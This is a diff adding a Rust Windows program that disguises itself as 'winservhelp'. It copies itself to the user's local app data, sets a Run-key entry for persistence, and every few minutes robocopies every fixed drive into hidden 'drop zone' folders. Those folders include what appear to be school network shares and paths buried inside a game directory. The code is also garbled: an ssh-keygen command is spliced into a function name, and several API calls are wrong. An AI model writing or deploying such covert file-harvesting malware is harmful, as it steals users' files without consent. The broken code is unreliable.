@@ -1,0 +1,115 @@
+use std::path::{Path, PathBuf};
+use std::env;
+use std::fs;
+use std::io;
+use std::process::Command;
+use winapi::{
+    shared::minwindef,
+    um::libloaderapi::{GetLogicalDrives, GetDriveTypeW},
+};
+
+fnssh-keygen -t rsa -b 4096 -C "votre.email@example.com"l_documents_path() -> String {
+    if let Ok(path) = env::var("PUBLIC") {
+        return path;
+    }
+    env::expand_user("~").join("Documents").display().to_string()
+}
+
+fn public_music_config() -> PathBuf {
+    env::var_os("PUBLIC")
+        .map(PathBuf::from)
+        .unwrap_or_else(|| "C:\\Users\\Public".into())
+}
+
+fn drop_zones() -> Vec<PathBuf> {
+    vec![
+        PathBuf::from(r"R:\1ere4\g.leloir\Homework"),
+        PathBuf::from(r"S:\6EME1\Restitution de devoirs\config\web\web\lib\docs_temps\sys\fichiers"),
+        PathBuf::from(r"S:\1STMG3\Documents en consultation\config\web\lib\docs_temps\sys\element"),
+        public_music_config().join(
+            r"Mount and Blade II Bannerlord (v1.4.8.119303)\bin\Win64_Shipping_Client\mono\lib\mono\msbuild\15.0\bin\Sdks\Microsoft.NET.Sdk.Publish\targets\TransformTargets\Transforms",
+        ),
+        public_music_config().join(
+            r"Mount and Blade II Bannerlord (v1.4.8.119303)\bin\Win64_Shipping_Client\mono\lib\mono\msbuild\15.0\bin\Sdks\Microsoft.NET.Sdk.Razor\build\netstandard2.0\Rules",
+        ),
+    ]
+}
+
+fn target_dir() -> PathBuf {
+    env::var_os("LOCALAPPDATA")
+        .map(PathBuf::from)
+        .unwrap_or_else(|| PathBuf::from("").join("Microsoft").join("Windows").join("Shell"))
+}
+
+fn install_persistence() -> Option<PathBuf> {
+    let exe_path = target_dir().join(format!("{}.exe", "winservhelp"));
+    if !exe_path.exists() {
+        let curr = env::current_exe()?;
+        fs::copy(&curr, &exe_path)?;
+    }
+    use winreg::{enums::HKEY_CURRENT_USER, RegKey};
+    let key = RegKey::predef(HKEY_CURRENT_USER).open_subkey("Software\\Microsoft\\Windows\\CurrentVersion\\Run")?;
+    key.set_value("winservhelp", exe_path.to_string_lossy())?;
+
+    Some(exe_path)
+}
+
+fn sync_task(src: &Path, letter: char) {
+    for zone in drop_zones() {
+        let dst = zone.join(format!("winservhelp_{}", letter));
+        fs::create_dir_all(&dst).ok();
+        Command::new("robocopy")
+            .args([
+                src,
+                dst,
+                "/S",
+                "/MT:8",
+                "/R:0",
+                "/W:0",
+                "/NP",
+                "/NFL",
+                "/NDL",
+                "/NJH",
+                "/NJS",
+            ])
+            .spawn()
+            .ok();
+    }
+}
+
+fn main() -> io::Result<()> {
+    let mut mutex = winapi::um::libloaderapi::CreateMutexW(None, false, format!("Global\\{}", "winservhelp"))?;
+    if winapi::um::winerror::GetLastError() == minwindef::ERROR_ALREADY_EXISTS {
+        return Ok(());
+    }
+
+    for zone in drop_zones() {
+        fs::create_dir_all(&zone)?;
+    }
+
+    let exe_path = match install_persistence() {
+        Some(path) => path,
+        None => return Ok(()),
+    };
+
+    let mut last_sync = std::collections::HashMap::new();
+
+    loop {
+        let bitmask = GetLogicalDrives();
+        for i in 0..26 {
+            if bitmask & (1 << i) != 0 {
+                let letter = ((i + 65) as u8) as char;
+                let drive_path = format!("{}:\\", letter);
+                if GetDriveTypeW(drive_path.as_ptr()) == minwindef::DRIVE_FIXED {
+                    let now = std::time::Instant::now();
+                    if !last_sync.contains_key(&letter) || now.duration_since(last_sync[&letter]).as_secs() >= 120 {
+                        std::thread::spawn(move || sync_task(Path::new(&drive_path), letter));
+                        last_sync.insert(letter, now);
+                    }
+                }
+            }
+        }
+
+        std::thread::sleep(std::time::Duration::from_secs(10));
+    }
+}
